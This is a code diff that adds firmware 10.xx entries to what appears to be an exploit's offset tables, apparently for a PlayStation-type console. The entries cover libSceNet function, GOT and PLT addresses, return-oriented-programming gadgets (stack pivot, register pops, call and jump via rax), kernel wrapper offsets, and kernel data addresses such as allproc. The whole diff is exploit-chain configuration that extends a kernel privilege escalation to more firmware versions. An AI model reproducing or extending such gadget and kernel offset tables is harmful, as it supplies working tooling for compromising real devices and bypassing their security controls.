@@ -48,6 +48,44 @@ _SCENET_13_20 = {
     'get_sysctl':     0x2D430,
 }
 
+_SCENET_10_00 = {
+    'buf_recv':       0x49170,
+    'buf_hdr':        0x49148,
+    'data_start':     0x49160,
+    'timer_mgr':      0x65228,
+    'session_head':   0x65218,
+    'dispatcher':     0x191C0,
+    'sendnotif':      0x17080,
+    'build_request':  0x20D60,
+    'pool_start':     0x440A8,
+    'pool_end':       0x640A4,
+    'n_align':        0x4000,
+    'n_range':        (0x800000000, 0x840000000),
+
+    'got_memset':     0x406E0,
+    'got_close':      0x406E8,
+
+    'plt_memcpy':     0x31740,
+    'plt_socketex':   0x317A0,
+    'plt_bind':       0x317B0,
+    'plt_listen':     0x317C0,
+    'plt_accept':     0x317D0,
+    'plt_ioctl':      0x31880,
+    'plt_read':       0x31900,
+    'plt_usleep':     0x319C0,
+    'plt_pthread_create': 0x31970,
+    'plt_pthread_join':   0x319B0,
+    'plt_pthread_mutex_unlock': 0x31A40,
+
+    'signal_eventloop': 0x20680,
+    'thread_exit':    0x1BA0,
+    'sync_signal':    0x1DD0,
+    'sync_obj_ptr':   0x40018,
+
+    'set_sysctl':     0x2D0E0,
+    'get_sysctl':     0x2D1B0,
+}
+
 _SCENET_11_00 = {
     'buf_recv':       0x49170,
     'buf_hdr':        0x49148,
@@ -125,6 +163,11 @@ _SCENET_12_70 = {
 }
 
 SCENET = {
+    '10.00': _SCENET_10_00,
+    '10.01': _SCENET_10_00,
+    '10.20': _SCENET_10_00,
+    '10.40': _SCENET_10_00,
+    '10.60': _SCENET_10_00,
     '11.00': _SCENET_11_00,
     '11.20': _SCENET_11_00,
     '11.40': _SCENET_11_00,
@@ -180,6 +223,22 @@ _LC_12_70 = {
     'memset_entry':  0x15BF0,
 }
 
+_LC_10_00 = {
+    'pop_rdi':       0x39CA2,
+    'pop_rsi':       0x431ED,
+    'pop_rdx':       0x570CD,
+    'pop_rax':       0x43719,
+    'pop_rcx':       0x43D8A,
+    'pivot':         0x3FB52,
+    'store':         0x191F7,
+    'load_rdi':      0x3C146,
+    'ret':           0x39CA3,
+    'pop_rbx_r14':   0xCC18B,
+    'call_rax':      0x00051,
+    'jmp_rax':       0x00092,
+    'memset_entry':  0x15D54,
+}
+
 _LC_11_00 = {
     'pop_rdi':       0x39CE2,
     'pop_rsi':       0x43B9D,
@@ -200,6 +259,11 @@ _LC_12_60 = dict(_LC_12_70)
 _LC_12_60['pop_rdx'] = 0x58683
 
 LC_GADGETS = {
+    '10.00': _LC_10_00,
+    '10.01': _LC_10_00,
+    '10.20': _LC_10_00,
+    '10.40': _LC_10_00,
+    '10.60': _LC_10_00,
     '11.00': _LC_11_00,
     '11.20': _LC_11_00,
     '11.40': _LC_11_00,
@@ -294,7 +358,24 @@ _LK_11_00.update({
     'clean_syscall':     0x003D7,
 })
 
+_LK_10_00 = dict(_LK_13_20)
+_LK_10_00.update({
+    'aio_submit_read':   0x175D0,
+    'aio_wait_single':   0x17410,
+    'aio_submit_rm':     0x17600,
+    'kernel_dlsym':      0x36570,
+    'sysctlbyname':      0x12260,
+    'pop_rbx_r14':       0x2E2DF,
+    'mov_r8_rbx_call_r14': 0x2ADEE,
+    'clean_syscall':     0x003D7,
+})
+
 LK_WRAPPERS = {
+    '10.00': _LK_10_00,
+    '10.01': _LK_10_00,
+    '10.20': _LK_10_00,
+    '10.40': _LK_10_00,
+    '10.60': _LK_10_00,
     '11.00': _LK_11_00,
     '11.20': _LK_11_00,
     '11.40': _LK_11_00,
@@ -344,7 +425,9 @@ KERNEL = {
     '9.40':  {'rtmsg2_ret': 0xac19e1, 'cpus': 0x2787ab0, 'ntpadj': 0x1a588e8, 'allproc': 0x33f5d50},
     '9.60':  {'rtmsg2_ret': 0xac1bc1, 'cpus': 0x2787ab0, 'ntpadj': 0x1a588e8, 'allproc': 0x33f5d50},
     '10.00': {'rtmsg2_ret': 0xadf87f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
+    '10.01': {'rtmsg2_ret': 0xadf87f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
     '10.20': {'rtmsg2_ret': 0xadfa9f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
+    '10.40': {'rtmsg2_ret': 0xadfa9f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
     '10.60': {'rtmsg2_ret': 0xadfa7f, 'cpus': 0x27a8130, 'ntpadj': 0x1a78978, 'allproc': 0x3425d70},
     '11.00': {'rtmsg2_ret': 0xb52b61, 'cpus': 0x2929e50, 'ntpadj': 0x1af9f18, 'allproc': 0x35a5d70},
     '11.20': {'rtmsg2_ret': 0xb52b61, 'cpus': 0x2929e50, 'ntpadj': 0x1af9f18, 'allproc': 0x35a5d70},
